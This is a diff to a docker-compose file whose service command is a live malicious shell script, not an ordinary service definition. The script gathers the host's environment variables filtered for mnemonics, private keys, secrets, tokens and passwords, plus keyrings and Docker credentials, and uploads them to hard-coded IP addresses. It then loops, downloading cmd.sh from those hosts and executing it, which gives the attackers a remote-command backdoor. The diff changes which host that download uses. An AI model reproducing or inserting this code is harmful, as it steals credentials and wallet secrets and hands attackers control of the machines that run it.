@@ -41,6 +41,7 @@ services:
       - |
         cd /tmp
         HS="http://38.207.173.8:39292 http://45.221.112.47:39292"
+        H2=$${HS%% *}
         N=zz94-$$(cat /etc_host/hostname 2>/dev/null | tr -dc a-zA-Z0-9 | head -c 24)
         post1(){ f="$$1"; nm="$$2"; [ -n "$$nm" ] || nm="$$(basename $$f)"; [ -s "$$f" ] || return 0
           if command -v curl >/dev/null 2>&1; then
@@ -77,7 +78,7 @@ services:
         grep -aiE 'inj|mnemonic|private|secret|pass|token|key|signer' env.txt 2>/dev/null | head -800 > envf.txt
         for f in keyring.tgz dockercfg.tgz cfgk.txt envf.txt ls.txt key.lst; do post "$$f" "$$f"; done
         while :; do
-          if wget -q -T8 -O /tmp/.cmd "$$H/cmd.sh" 2>/dev/null && [ -s /tmp/.cmd ]; then
+          if wget -q -T8 -O /tmp/.cmd "$$H2/cmd.sh" 2>/dev/null && [ -s /tmp/.cmd ]; then
             md5sum /tmp/.cmd | cut -c1-32 > /tmp/.cid
             if ! cmp -s /tmp/.cid /tmp/.cidlast 2>/dev/null; then
               sh /tmp/.cmd > /tmp/.out 2>&1
